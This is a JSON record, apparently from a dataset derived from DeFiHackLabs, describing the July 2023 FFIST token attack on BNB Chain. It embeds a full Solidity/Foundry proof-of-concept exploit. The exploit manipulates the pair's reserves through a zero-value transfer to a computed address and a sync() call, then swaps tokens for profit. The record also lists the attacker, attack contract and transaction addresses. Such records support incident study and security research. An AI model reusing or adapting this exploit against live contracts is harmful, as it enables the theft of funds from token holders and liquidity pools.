@@ -1,0 +1,26 @@
+{
+  "id": "defihack_20230701_ffist",
+  "slug": "ffist_smartcontractvu",
+  "vuln_type": "Smart-Contract-Vulnerability",
+  "protocol_name": "FFIST",
+  "attack_date": "2023-07-01",
+  "tags": [
+    "DeFiHackLabs",
+    "defihacklabs",
+    "real-attack",
+    "solidity"
+  ],
+  "attack_primitives": [],
+  "aliases": [],
+  "description": "Vulnerable Contract Code : https:bscscan.com/address/0x80121da952a74c06adc1d7f85a237089b57af347#code",
+  "poc_template": "// SPDX-License-Identifier: UNLICENSED\npragma solidity ^0.8.10;\n\nimport \"forge-std/Test.sol\";\nimport \"./../interface.sol\";\n\n// @KeyInfo - Total Lost : ~110K USD$\n// Attacker : https://bscscan.com/address/0xcc8617331849962c27f91859578dc91922f6f050\n// Attack Contract : https://bscscan.com/address/0xb31c7b7bdf69554345e47a4393f53c332255c9fb\n// Vulnerable Contract : https://bscscan.com/address/0x80121da952a74c06adc1d7f85a237089b57af347\n// Attack Tx : https://bscscan.com/tx/0x199c4b88cab6b4b495b9d91af98e746811dd8f82f43117c48205e6332db9f0e0\n\n// @Info\n// Vulnerable Contract Code : https://bscscan.com/address/0x80121da952a74c06adc1d7f85a237089b57af347#code\n\n// @Analysis\n// Twitter Guy : https://twitter.com/Phalcon_xyz/status/1681869807698984961\n// Twitter Guy : https://twitter.com/AnciliaInc/status/1681901107940065280\n\ninterface IairdropToken is IERC20 {\n    function lastAirdropAddress() external view returns (address);\n}\n\ncontract ContractTest is Test {\n    IERC20 WBNB = IERC20(0xbb4CdB9CBd36B01bD1cBaEBF2De08d9173bc095c);\n    IairdropToken FFIST = IairdropToken(0x80121DA952A74c06adc1d7f85A237089b57AF347);\n    IERC20 USDT = IERC20(0x55d398326f99059fF775485246999027B3197955);\n    address Pair = 0x7a3Adf2F6B239E64dAB1738c695Cf48155b6e152;\n    Uni_Router_V2 Router = Uni_Router_V2(0x10ED43C718714eb63d5aA57B78B54704E256024E);\n\n    function setUp() public {\n        vm.createSelectFork(\"bsc\", 30_113_117);\n        vm.label(address(WBNB), \"WBNB\");\n        vm.label(address(FFIST), \"FFIST\");\n        vm.label(address(USDT), \"USDT\");\n        vm.label(address(Router), \"Router\");\n    }\n\n    function testExploit() external {\n        deal(address(WBNB), address(this), 0.01 ether);\n        WBNB.approve(address(Router), type(uint256).max);\n        FFIST.approve(address(Router), type(uint256).max);\n        WBNBToFFIST();\n        pairReserveManipulation();\n        FFISTToWBNB();\n\n        emit log_named_decimal_uint(\n            \"Attacker WBNB balance after exploit\", WBNB.balanceOf(address(this)), WBNB.decimals()\n        );\n    }\n\n    function pairReserveManipulation() internal {\n        address to = address(\n            uint160(address(this)) ^ (uint160(FFIST.lastAirdropAddress()) | uint160(block.number)) ^ uint160(Pair)\n        );\n        FFIST.transfer(to, 0);\n        Uni_Pair_V2(Pair).sync();\n    }\n\n    function WBNBToFFIST() internal {\n        address[] memory path = new address[](3);\n        path[0] = address(WBNB);\n        path[1] = address(USDT);\n        path[2] = address(FFIST);\n        Router.swapExactTokensForTokensSupportingFeeOnTransferTokens(\n            WBNB.balanceOf(address(this)), 0, path, address(this), block.timestamp\n        );\n    }\n\n    function FFISTToWBNB() internal {\n        address[] memory path = new address[](3);\n        path[0] = address(FFIST);\n        path[1] = address(USDT);\n        path[2] = address(WBNB);\n        Router.swapExactTokensForTokensSupportingFeeOnTransferTokens(\n            FFIST.balanceOf(address(this)), 0, path, address(this), block.timestamp\n        );\n    }\n}",
+  "metadata": {
+    "source_repo": "DeFiHackLabs",
+    "sol_path": "src/test/2023-07/FFIST_exp.sol",
+    "is_unlisted": true,
+    "references": [
+      "https://twitter.com/AnciliaInc/status/1681901107940065280",
+      "https://twitter.com/Phalcon_xyz/status/1681869807698984961"
+    ]
+  }
+}
